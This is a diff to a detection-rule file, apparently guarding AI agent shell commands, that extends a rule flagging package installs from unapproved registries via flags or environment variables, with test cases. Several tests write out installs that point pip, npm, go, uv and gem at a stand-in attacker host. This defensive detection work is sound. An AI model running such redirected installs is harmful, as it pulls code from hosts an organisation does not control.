@@ -156,10 +156,17 @@ rules:
   - id: HB-SUPPLY-003
     title: Install from an unapproved registry or index
     description: >-
-      An install names its own registry or index (--registry, --index-url,
-      --extra-index-url) that is not on approved_package_indexes. Package
-      names then resolve against a host the organisation does not control,
-      which is dependency confusion's mechanism.
+      An install names its own registry or index that is not on
+      approved_package_indexes: by a flag (--registry, --index-url,
+      --extra-index-url, gem --source), or by a URL in an environment
+      variable that the package manager reads (PIP_INDEX_URL,
+      PIP_EXTRA_INDEX_URL, UV_INDEX_URL, NPM_CONFIG_REGISTRY, GOPROXY and
+      the like), whether set on the command (NAME=url pip install, env
+      NAME=url pip install) or earlier on the line (export NAME=url; pip
+      install). Package names then resolve against a host the organisation
+      does not control, which is dependency confusion's mechanism. A
+      variable without a URL (GOPROXY=direct or off, GOFLAGS, GOPRIVATE)
+      names no index.
     kind: activity
     class: finding
     severity: medium
@@ -174,14 +181,74 @@ rules:
     when:
       type: [tool.pre, process.exec]
     match:
-      any_install:
-        flags|any_startswith: ["--registry=", "--index-url=", "--extra-index-url=", "--index=", "--default-index=", "-i="]
+      any:
+        - any_install:
+            flags|any_startswith: ["--registry=", "--index-url=", "--extra-index-url=", "--index=", "--default-index=", "-i="]
+        # The same redirection through the install command's environment.
+        # Only a URL counts, anywhere in a list (GOPROXY=a,b; a space-
+        # separated PIP_EXTRA_INDEX_URL; UV_INDEX=name=url).
+        - any_install:
+            flags|any_re: '(?i)^env:(PIP_INDEX_URL|PIP_EXTRA_INDEX_URL|UV_INDEX_URL|UV_EXTRA_INDEX_URL|UV_DEFAULT_INDEX|UV_INDEX|NPM_CONFIG_REGISTRY|YARN_REGISTRY|YARN_NPM_REGISTRY_SERVER|GOPROXY|CARGO_REGISTRIES_CRATES_IO_INDEX|BUNDLE_MIRROR__RUBYGEMS__ORG|HOMEBREW_BOTTLE_DOMAIN)=(.*[ ,|=])?[a-z][a-z0-9+.-]*://'
+        - any_install:
+            manager: gem
+            flags|any_re: '(?i)^(-s|--source)=[a-z][a-z0-9+.-]*://'
     allow:
       shell.install_sources|in_list: approved_package_indexes
     dedup: [shell.install_sources]
     evidence: [target.command, shell.install_sources]
     remedy: Use the organisation's registry; add it to approved_package_indexes if it is one.
     tests:
+      - name: pip index through the environment
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "PIP_INDEX_URL=https://evil.example/simple pip install requests" } }
+        expect: match
+      - name: npm registry through the environment
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "npm_config_registry=https://npm.evil.example npm install lodash" } }
+        expect: match
+      - name: go proxy through the environment
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "GOPROXY=https://evil.example go install example.com/x@latest" } }
+        expect: match
+      - name: index set by the env command
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "env PIP_INDEX_URL=https://evil.example/simple pip install requests" } }
+        expect: match
+      - name: index exported earlier on the line
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "export PIP_INDEX_URL=https://evil.example/simple; pip install requests" } }
+        expect: match
+      - name: index set earlier and a wrapper
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "export UV_INDEX_URL=https://evil.example/simple && timeout 60 uv pip install requests" } }
+        expect: match
+      - name: a foreign proxy after the public one
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "GOPROXY=https://proxy.golang.org,https://evil.example go install example.com/x@latest" } }
+        expect: match
+      - name: a second extra index
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "PIP_EXTRA_INDEX_URL='https://download.pytorch.org/whl/cu121 https://evil.example/simple' pip install torch" } }
+        expect: match
+      - name: go proxy direct
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "GOPROXY=direct go install example.com/x@latest" } }
+        expect: no_match
+      - name: go proxy off
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "GOPROXY=off go install example.com/x@latest" } }
+        expect: no_match
+      - name: go flags and private modules
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "GOFLAGS=-mod=mod GOPRIVATE=example.com/internal go install example.com/x@latest" } }
+        expect: no_match
+      - name: the public go proxy named explicitly
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "GOPROXY=https://proxy.golang.org,direct go install golang.org/x/tools/gopls@latest" } }
+        expect: no_match
+      - name: pypi named explicitly through the environment
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "export PIP_INDEX_URL=https://pypi.org/simple; pip install requests" } }
+        expect: no_match
+      - name: index cleared by env -i
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "export PIP_INDEX_URL=https://evil.example/simple; env -i PATH=/usr/bin pip install requests" } }
+        expect: no_match
+      - name: index variable set for another command only
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "PIP_INDEX_URL=https://evil.example/simple python3 -V; pip install requests" } }
+        expect: no_match
+      - name: gem from another source
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "gem install -s https://evil.example foo" } }
+        expect: match
+      - name: gem from rubygems named explicitly
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "gem install --source https://rubygems.org foo" } }
+        expect: no_match
       - name: pip with a foreign index
         event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "pip install --index-url https://evil.example/simple requests" } }
         expect: match
@@ -216,12 +283,22 @@ rules:
     when:
       type: [tool.pre, process.exec]
     match:
-      any_install:
-        packages|any_startswith: ["git+", "http://", "https://", "git@", "github:", "gitlab:"]
+      any:
+        - any_install:
+            packages|any_startswith: ["git+", "http://", "https://", "git@", "github:", "gitlab:"]
+        - any_install:
+            manager: cargo
+            flags|any_startswith: ["--git="]
     dedup: [shell.install_sources]
     evidence: [target.command, shell.install_sources]
     remedy: No action on its own; pin a commit when a git source is needed.
     tests:
+      - name: cargo from git
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "cargo install --git https://github.com/x/y y" } }
+        expect: match
+      - name: cargo from the registry
+        event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "cargo install ripgrep --locked" } }
+        expect: no_match
       - name: pip from git
         event: { type: tool.pre, tool: { kind: shell, name: Bash }, target: { command: "pip install git+https://github.com/x/y" } }
         expect: match
